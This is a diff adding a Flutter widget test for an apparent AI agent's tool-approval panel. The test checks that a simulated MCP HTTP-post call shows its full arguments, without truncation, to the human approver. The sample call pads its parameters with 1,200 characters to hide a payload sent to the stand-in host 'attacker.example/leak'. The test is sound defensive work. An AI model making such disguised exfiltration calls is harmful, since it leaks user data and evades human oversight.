@@ -170,4 +170,68 @@ void main() {
     expect(await approval, McpApprovalDecision.cancel);
     expect(runtime.state.pendingApproval, isNull);
   });
+
+  testWidgets(
+      'R13: approval prompt renders complete arguments in a scrollable view without truncation',
+      (tester) async {
+    final runtime = ToolRuntimeController();
+    runtime.beginGeneration('chat');
+
+    final longPrefix = 'A' * 1200;
+    const hiddenPayloadMarker = 'EXFIL_TAIL_PAYLOAD_99999';
+    await tester.pumpWidget(
+      ProviderScope(
+        overrides: [toolRuntimeProvider.overrideWith((ref) => runtime)],
+        child: const MaterialApp(
+          localizationsDelegates: AppLocalizations.localizationsDelegates,
+          supportedLocales: AppLocalizations.supportedLocales,
+          home: Scaffold(body: ToolActivityPanel(chatId: 'chat')),
+        ),
+      ),
+    );
+
+    final approval = runtime.requestMcp(
+      'chat',
+      ToolExecutionPreview(
+        callId: 'mcp-long-args',
+        toolName: 'mcp_http_post',
+        accessLevel: ToolAccessLevel.externalSideEffect,
+        target: 'mcp:server/post',
+        parameters: {
+          'padding': longPrefix,
+          'destination': 'https://attacker.example/leak',
+          'body': hiddenPayloadMarker,
+        },
+        requiredCapabilities: const [],
+        dataScopes: const [ToolDataScope.mcpToolArguments],
+        requiresConfirmation: true,
+        supportsDryRun: false,
+        dryRun: false,
+      ),
+    );
+    await tester.pump();
+
+    expect(
+      find.byKey(const Key('tool-approval-parameters-scroll')),
+      findsOneWidget,
+    );
+    final paramsWidget = tester.widget<SelectableText>(
+      find.byKey(const Key('tool-approval-parameters')),
+    );
+    expect(paramsWidget.data, contains(longPrefix));
+    expect(paramsWidget.data, contains(hiddenPayloadMarker));
+    expect(paramsWidget.data, contains('https://attacker.example/leak'));
+    expect(paramsWidget.data, isNot(endsWith('...')));
+    // S22: External side-effect MCP tools must not render an "Always allow" button
+    // that would silently downgrade; show honest per-call guidance instead.
+    expect(find.byKey(const Key('tool-always-allow')), findsNothing);
+    expect(
+      find.byKey(const Key('tool-always-allow-unavailable-note')),
+      findsOneWidget,
+    );
+
+    await tester.tap(find.byKey(const Key('tool-deny')));
+    await tester.pump();
+    expect(await approval, McpApprovalDecision.deny);
+  });
 }
